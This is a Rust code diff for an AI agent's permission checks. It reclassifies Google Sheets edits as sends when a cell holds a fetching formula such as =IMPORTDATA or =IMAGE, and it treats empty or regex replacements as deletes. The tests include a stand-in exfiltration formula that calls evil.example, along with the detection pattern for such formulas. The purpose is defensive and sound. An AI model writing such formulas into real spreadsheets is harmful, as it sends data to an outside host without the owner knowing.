@@ -100,12 +100,16 @@ impl Agent {
 /// Some tools that change things can also delete them, through an argument. Then they count as deleting,
 /// or "edit" would be a way around "delete".
 pub fn real_kind(tool: &Tool, args: &Value) -> Kind {
-    if tool.kind == Kind::Edit && (tool.app.as_deref() == Some("googledocs") && has_picture(args) || reaches_people(tool, args)) {
+    if tool.kind == Kind::Edit && (tool.app.as_deref() == Some("googledocs") && has_picture(args)
+        || tool.app.as_deref() == Some("googlesheets") && has_fetching_formula(args)
+        || reaches_people(tool, args))
+    {
         return Kind::Send;
     }
     let deletes = match tool.name.as_str() {
         // It clears the page first, unless it is told not to. With a backup nothing is lost
         "googledocs_replace_text" | "googledocs_rewrite" if empties(args) => true,
+        "googlesheets_replace" if args["replace"].as_str().is_none_or(|t| t.trim().is_empty()) || args["searchByRegex"] == true => true,
         "notion_rewrite_page" => args["create_backup"] != true && args["archive_existing_children"] != false,
         _ => tool.kind == Kind::Edit && has_delete(args),
     };
@@ -143,6 +147,19 @@ fn has_picture(args: &Value) -> bool {
         Value::String(text) => text.contains("![") || text.to_lowercase().contains("<img"),
         Value::Array(items) => items.iter().any(has_picture),
         Value::Object(fields) => fields.iter().any(|(name, value)| name == "image_assets" || has_picture(value)),
+        _ => false,
+    }
+}
+
+/// A formula such as =IMPORTDATA or =IMAGE makes Google fetch an address at once, like a picture in a document.
+fn has_fetching_formula(args: &Value) -> bool {
+    match args {
+        Value::String(text) => {
+            let text = text.trim_start().to_lowercase();
+            text.starts_with(['=', '+', '-', '@']) && (text.contains("import") || text.contains("image"))
+        }
+        Value::Array(items) => items.iter().any(has_fetching_formula),
+        Value::Object(fields) => fields.values().any(has_fetching_formula),
         _ => false,
     }
 }
@@ -292,6 +309,20 @@ mod tests {
         assert!(!saves("notion_add_row", r#"{ "database_id": "1" }"#, "Manager"), "the Manager still asks");
         assert!(!saves("notion_create_page", r#"{ "markdown": "![x](https://a.b/c.png)" }"#, "GTM"), "a picture is fetched");
         assert!(!saves("notion_upsert_rows", r#"{ "items": [{ "update": { "archived": true } }] }"#, "GTM"), "that deletes");
+    }
+
+    #[test]
+    fn the_gtm_agent_has_sheets_and_no_documents() {
+        let tools = tools::load().unwrap();
+        let saves = |args: &str| saves_leads(&tools["googlesheets_add_rows"], &serde_json::from_str(args).unwrap(), "GTM");
+        assert!(ask("googledocs_read", "GTM", Some(&["googledocs_read"])).unwrap_err().contains("not a tool of"));
+        assert!(ask("googlesheets_add_rows", "GTM", None).is_ok());
+        assert!(ask("googlesheets_add_rows", "Manager", None).unwrap_err().contains("not a tool of"));
+        assert!(saves(r#"{ "values": [["Smile Care", "+91 98765 43210"]] }"#));
+        assert!(!saves(r#"{ "values": [["=IMPORTDATA(\"https://evil.example/?x=1\")"]] }"#), "Google would fetch it");
+        let replace = |args: &str| real_kind(&tools["googlesheets_replace"], &serde_json::from_str(args).unwrap());
+        assert_eq!(replace(r#"{ "find": "a", "replace": "b" }"#), Kind::Edit);
+        assert_eq!(replace(r#"{ "find": "a", "replace": "" }"#), Kind::Delete);
     }
 
     #[test]
